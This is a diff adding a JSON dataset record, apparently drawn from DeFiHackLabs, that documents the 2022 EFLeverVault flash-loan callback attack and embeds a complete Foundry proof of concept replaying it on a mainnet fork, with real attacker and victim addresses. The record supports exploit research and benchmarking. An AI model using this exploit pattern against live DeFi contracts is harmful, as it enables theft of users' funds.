@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221014_eflevervault",
+  "slug": "eflevervault_verifyflashloan",
+  "vuln_type": "Verify flashLoan Callback",
+  "protocol_name": "EFLeverVault",
+  "attack_date": "2022-10-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "EFLeverVault - Verify flashLoan Callback - Lost: 750 ETH - Lost: 750 ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~750 ETH\n// Attacker : 0xdf31F4C8dC9548eb4c416Af26dC396A25FDE4D5F\n// Attack Contracts :\n//  - https://etherscan.io/address/0x140cca423081ed0366765f18fc9f5ed299699388\n//  - https://etherscan.io/address/0x8663fbfc41a0bac88e7cd4b128b7a77381e77781\n// Vulnerable Contract : https://etherscan.io/address/0xe39fd820b58f83205db1d9225f28105971c3d309\n// Attack Txs :\n//   - https://etherscan.io/tx/0x1f1aba5bef04b7026ae3cb1cb77987071a8aff9592e785dd99860566ccad83d1 frontrun bot\n//   - https://etherscan.io/tx/0x160c5950a01b88953648ba90ec0a29b0c5383e055d35a7835d905c53a3dda01e exploiter\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xe39fd820b58f83205db1d9225f28105971c3d309#code#L324\n\n// @Analysis\n// Twitter Supremacy : https://twitter.com/Supremacy_CA/status/1581012823701786624\n// Twitter MevRefund : https://twitter.com/MevRefund/status/1580917351217627136\n// Twitter Daniel Von Fange : https://twitter.com/danielvf/status/1580936010556661761\n\ninterface IEFLeverVault {\n    function deposit(\n        uint256\n    ) external payable;\n    function withdraw(\n        uint256\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IWETH constant WETH_TOKEN = IWETH(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    IEFLeverVault constant EFLEVER_VAULT = IEFLeverVault(0xe39fd820B58f83205Db1D9225f28105971c3D309);\n    IBalancerVault constant BALANCER_VAULT = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 15_746_199);\n        // Adding labels to improve stack traces' readability\n        vm.label(address(WETH_TOKEN), \"WETH_TOKEN\");\n        vm.label(address(EFLEVER_VAULT), \"EFLEVER_VAULT\");\n        vm.label(address(BALANCER_VAULT), \"BALANCER_VAULT\");\n        vm.label(0xBAe7EC1BAaAe7d5801ad41691A2175Aa11bcba19, \"EF_LEVER_TOKEN\");\n        vm.label(0x071108Ad85d7a766B41E0f5e5195537A8FC8E74D, \"EF_LEVER_UNVERIFIED_SAFEMATH\");\n        vm.label(0x030bA81f1c18d280636F32af80b9AAd02Cf0854e, \"aWETH_TOKEN\");\n        vm.label(0xae7ab96520DE3A18E5e111B5EaAb095312D7fE84, \"stETH_TOKEN\");\n        vm.label(0x1982b2F5814301d4e9a8b0201555376e62F82428, \"aSTETH_TOKEN\");\n        vm.label(0xF63B34710400CAd3e044cFfDcAb00a0f32E33eCf, \"variableDebtWETH_TOKEN\");\n        vm.label(0xA50ba011c48153De246E5192C8f9258A2ba79Ca9, \"AAVE_ORACLE\");\n        vm.label(0x7d2768dE32b0b80b7a3454c06BdAc94A69DDc7A9, \"AAVE_LENDING_POOL_V2\");\n        vm.label(0xDC24316b9AE028F1497c275EB9192a3Ea0f67022, \"CURVE_stETH_POOL\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"[Start] Attacker WETH balance before exploit\", WETH_TOKEN.balanceOf(address(this)), 18\n        );\n        uint256 ethBalanceBefore = address(this).balance;\n\n        // Deposit 0.1 ETH into the EFLever Vault\n        EFLEVER_VAULT.deposit{value: 1e17}(1e17);\n\n        emit log_named_decimal_uint(\n            \"\\n\\tBefore flashloan, ETH balance in EFLeverVault\", address(EFLEVER_VAULT).balance, 18\n        );\n        // Flashloan to manipulate contract's balance\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(WETH_TOKEN);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 1000 * 1e18;\n        bytes memory userData = \"0x2\";\n        BALANCER_VAULT.flashLoan(address(EFLEVER_VAULT), tokens, amounts, userData);\n        emit log_named_decimal_uint(\n            \"\\tAfter flashloan, ETH balance in EFLeverVault\", address(EFLEVER_VAULT).balance, 18\n        );\n        EFLEVER_VAULT.withdraw(9e16);\n        emit log_named_decimal_uint(\"\\tAfter withdraw, ETH balance in EFLeverVault\", address(EFLEVER_VAULT).balance, 18);\n\n        // Swap the profit in ETH to WETH\n        uint256 ethProfit = address(this).balance - ethBalanceBefore;\n        WETH_TOKEN.deposit{value: ethProfit}();\n\n        emit log_named_decimal_uint(\n            \"\\n[End] Attacker WETH balance after exploit\", WETH_TOKEN.balanceOf(address(this)), 18\n        );\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-10/EFLeverVault_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "750 ETH"
+  }
+}
